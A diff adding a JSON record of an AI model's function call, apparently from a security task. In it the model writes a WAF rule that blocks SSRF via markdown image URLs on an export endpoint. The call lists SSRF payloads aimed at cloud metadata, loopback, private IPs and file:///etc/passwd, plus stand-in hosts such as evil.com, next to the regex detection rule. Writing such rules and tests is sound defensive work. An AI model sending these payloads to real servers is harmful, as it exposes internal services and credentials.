@@ -1,0 +1,265 @@
+{
+ "request_sha256": "209c8a2357ad1f53cdaa2959daf6feb6a8a12798522edb148c30e3e9c83c2c5d",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "ssrf",
+          "capability": "Attacker controls the markdown content sent to /api/files/export-content and can embed image URLs (via ![](URL) syntax) that cause the server to make arbitrary HTTP requests to internal services, cloud metadata endpoints (169.254.169.254), localhost, and private IP ranges when exporting to PDF, DOCX, or PPTX formats.",
+          "invariant": "The server must never make outbound HTTP requests to private, loopback, link-local, or cloud-metadata IP addresses when processing user-supplied markdown image URLs. Only relative paths, data URIs, and http/https to explicit public IPs are allowed (domain names are blocked since WAF cannot verify DNS resolution).",
+          "attacker_inputs": "POST /api/files/export-content with JSON body {\"content\": \"...![](http://169.254.169.254/latest/meta-data/)...\", \"format\": \"pdf\"} (or docx, pptx). The content field is parsed for markdown image syntax ![](URL) and each URL is passed to _download_image_to_temp() which fetches it.",
+          "legitimate_traffic": "Authenticated users export their own markdown content to various formats. Content may contain image references as relative paths (/images/local.png) or data URIs (data:image/png;base64,...). Absolute URLs with schemes (http://, https://, //) are not used in legitimate traffic because the application stores images locally.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block SSRF via markdown image URLs in the export-content endpoint. The content field contains markdown with ![](URL) syntax. The fix validates URLs in _validate_url() to reject non-http/https schemes, private IPs, and the cloud metadata IP. Since the WAF cannot perform DNS resolution to verify domain names don't resolve to internal IPs, this rule conservatively blocks all absolute URLs (any scheme:// or protocol-relative //) in markdown image syntax, allowing only relative paths and data URIs.",
+           "methods": [
+            "POST"
+           ],
+           "path_match": "route",
+           "path": "/api/files/export-content",
+           "conditions": [
+            {
+             "target": "ARGS:content",
+             "operator": "rx",
+             "value": "!\\[[^\\]]*\\]\\((?:(?!data:)[a-z][a-z0-9+.-]*://|//)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Cookie",
+             "value": "session=valid_session_cookie"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"Hello ![](http://169.254.169.254/latest/meta-data/)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid_token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"Test ![](http://10.0.0.1/admin)\", \"format\": \"docx\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](http://127.0.0.1:8080/secret)\", \"format\": \"pptx\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](http://192.168.1.1/config)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](http://[::1]/internal)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](ftp://internal.server/file)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](file:///etc/passwd)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](//169.254.169.254/latest/meta-data/)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](http://attacker.example.com/steal)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"![](https://evil.com/track)\", \"format\": \"pdf\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Cookie",
+             "value": "session=valid_session_cookie"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"Hello ![](/images/local.png)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid_token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"My doc with ![](data:image/png;base64,abc123) and text\", \"format\": \"docx\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"No images here, just text\", \"format\": \"pptx\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"Relative path ![](../uploads/image.jpg)\", \"format\": \"pdf\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/files/export-content",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"content\": \"Data URI ![](data:image/jpeg;base64,/9j/4AAQ)\", \"format\": \"pdf\"}"
+          }
+         ]
+        },
+        "id": "call-76795a48-8f34-4157-905c-0331c5ef5168"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 30359,
+   "candidatesTokenCount": 6635,
+   "thoughtsTokenCount": 4849
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
